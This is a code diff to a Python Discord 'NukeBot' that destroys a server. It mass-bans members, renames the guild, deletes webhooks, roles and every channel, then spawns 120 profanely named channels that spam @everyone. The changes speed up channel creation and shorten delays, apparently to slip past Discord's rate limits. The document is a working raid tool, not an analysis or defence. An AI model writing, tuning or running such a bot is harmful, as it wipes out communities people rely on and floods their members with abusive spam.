@@ -136,7 +136,13 @@ class NukeBot(commands.Bot):
                         pass
             await asyncio.gather(*(do_ban(m) for m in targets))
 
-        # 2. DELETE WEBHOOKS (Cleans up old ones, doesn't create new)
+        # 2. CHANGE SERVER NAME
+        try:
+            await GUARD.run(f"guild_edit:{guild.id}", lambda: guild.edit(name="bye", reason="Nuked."))
+        except Exception as e:
+            errors.append(f"rename failed: {e}")
+
+        # 3. DELETE WEBHOOKS
         try:
             hooks = await GUARD.run(f"webhooks:{guild.id}", lambda: guild.fetch_webhooks())
             async def kill_hook(wh):
@@ -146,7 +152,7 @@ class NukeBot(commands.Bot):
             await asyncio.gather(*(kill_hook(w) for w in hooks))
         except: pass
 
-        # 3. DELETE ROLES
+        # 4. DELETE ROLES
         roles = [r for r in guild.roles if not r.is_default() and not r.managed]
         sem_r = asyncio.Semaphore(10)
         async def kill_role(r):
@@ -157,7 +163,7 @@ class NukeBot(commands.Bot):
                 except: pass
         await asyncio.gather(*(kill_role(r) for r in roles))
 
-        # 4. DELETE CHANNELS
+        # 5. DELETE CHANNELS
         channels = list(guild.channels)
         sem_c = asyncio.Semaphore(10)
         async def kill_channel(ch):
@@ -168,14 +174,14 @@ class NukeBot(commands.Bot):
                 except: pass
         await asyncio.gather(*(kill_channel(c) for c in channels))
 
-        # 5. NATIVE CHANNEL SPAM (No Webhooks, Just Bot Messages)
+        # 6. CHANNEL SPAM (Faster)
         async def create_and_spam(_i: int):
             try:
                 # Create Channel
                 ch = await GUARD.run(f"create:{guild.id}", lambda: guild.create_text_channel(name="𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", reason="Nuked."))
                 
-                # Send 15 messages (stays under the 5 msg/5 sec limit per channel)
-                for _ in range(15):
+                # Send 10 messages rapidly (tight window)
+                for _ in range(10):
                     try:
                         await GUARD.run(f"msg:{ch.id}", lambda: ch.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True)))
                     except:
@@ -184,12 +190,12 @@ class NukeBot(commands.Bot):
             except Exception:
                 pass
 
-        # Fire 80 channels in batches of 20
-        for i in range(0, 80, 20):
-            await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 20)))
-            await asyncio.sleep(1.5) # Wait 1.5s between batches to let the API cool down
+        # Fire 120 channels in batches of 30 (Faster spawning)
+        for i in range(0, 120, 30):
+            await asyncio.gather(*(create_and_spam(j) for j in range(i, i + 30)))
+            await asyncio.sleep(0.8) # Tight 0.8s sleep to dodge the global lock
 
-        # 6. REPORT
+        # 7. REPORT
         embed = discord.Embed(
             title="☢️ COMPLETE",
             description=f"**banned:** {counts['banned']}\n**deleted:** {counts['channels']} ch · {counts['roles']} roles\n**created:** {counts['created']} channels\n**by:** {interaction.user.mention}",
